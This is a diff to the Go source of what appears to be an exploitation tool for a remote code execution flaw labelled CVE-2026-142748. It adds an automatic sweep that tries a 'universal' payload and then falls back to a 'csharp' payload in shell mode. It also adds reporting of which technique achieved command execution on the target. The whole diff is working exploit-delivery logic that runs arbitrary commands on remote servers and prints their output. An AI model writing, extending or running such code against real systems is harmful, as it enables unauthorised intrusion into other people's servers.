@@ -1117,6 +1117,13 @@ type nemesExecResult struct {
 	tried    int
 	viable   int
 	lastBody string
+	// Which technique actually ran. Equals o.technique for a direct call; for a
+	// technique=auto sweep it reflects the leg that produced the final result
+	// ("universal", or "csharp" if the universal leg missed entirely).
+	landedTechnique string
+	// For a csharp fallback the sweep may coerce execMode (temp → shell). This
+	// records what actually ran so the header line and the JSON record match.
+	landedExecMode string
 }
 
 // nemesBuildCmdline assembles the command line delivered through the cmd header.
@@ -1139,6 +1146,47 @@ func nemesBuildCmdline(command string, m *nemesMarks) string {
 //                    header) and reflects stdout in the response body. One request,
 //                    no disk artifacts; stdout only.
 func nemesExec(st *httpStats, target string, o nemesOptions, command string, readRetries int, readDelay time.Duration) nemesExecResult {
+	// Technique=auto: sweep universal (user's execMode) then csharp (coerced to
+	// shell, the only exec payload csharp has). Fallback is the same ordering as
+	// the check hook — a target that the check only lands via csharp (e.g. one
+	// with a lowered UrlSegmentMaxLength that rejects the bigger universal
+	// payload) still gets a working exec.
+	if o.technique == "auto" {
+		uni := o
+		uni.technique = "universal"
+		res := nemesExec(st, target, uni, command, readRetries, readDelay)
+		if res.landedTechnique == "" {
+			res.landedTechnique = "universal"
+		}
+		if res.landedExecMode == "" {
+			res.landedExecMode = uni.execMode
+		}
+		if res.ok || res.viable > 0 {
+			return res
+		}
+		// Universal didn't land anywhere; try csharp. csharp has no temp (VB-only
+		// spawn/read); coerce to shell so the one-request payload runs. User-pinned
+		// shell/psi/stage are preserved as-is.
+		cs := o
+		cs.technique = "csharp"
+		if cs.execMode == "" || cs.execMode == "temp" {
+			cs.execMode = "shell"
+		}
+		csRes := nemesExec(st, target, cs, command, readRetries, readDelay)
+		if csRes.landedTechnique == "" {
+			csRes.landedTechnique = "csharp"
+		}
+		if csRes.landedExecMode == "" {
+			csRes.landedExecMode = cs.execMode
+		}
+		// On total miss across both techniques, surface universal's status (more
+		// informative — e.g. "400 Bad Request" vs csharp's "404 Not Found" on an
+		// absent Microsoft.NET path).
+		if !csRes.ok && csRes.viable == 0 {
+			return res
+		}
+		return csRes
+	}
 	switch o.execMode {
 	case "shell":
 		return nemesExecShell(st, target, o, command)
@@ -1688,7 +1736,16 @@ func nemesRunExecTarget(st *httpStats, target string, o nemesOptions, command st
 		color.HiBlackString("(CVE-2026-142748 exec, technique=%s)", o.technique))
 	printHuman(color.HiBlackString("    command: %s", command))
 	res := nemesExec(st, target, o, command, 3, 500*time.Millisecond)
+	// Report the technique that actually landed (may differ from o.technique when
+	// o.technique="auto" swept universal→csharp).
+	tech := res.landedTechnique
+	if tech == "" {
+		tech = o.technique
+	}
 	if res.ok {
+		if o.technique == "auto" && tech != "" {
+			printHuman(color.HiBlackString("    (sweep landed via %s, exec=%s)", tech, res.landedExecMode))
+		}
 		printHuman(color.New(color.FgHiRed, color.Bold).Sprint("    [RCE] command executed:"))
 		if res.stdout != "" {
 			printHuman(res.stdout)
@@ -1709,7 +1766,7 @@ func nemesRunExecTarget(st *httpStats, target string, o nemesOptions, command st
 	if args.Output != "human" {
 		printJSON(nemesOutput{
 			Type: "nemesiis", Cve: "CVE-2026-142748", Mode: "exec", Target: target,
-			Technique: o.technique, Vulnerable: res.ok,
+			Technique: tech, Vulnerable: res.ok,
 		})
 	}
 }
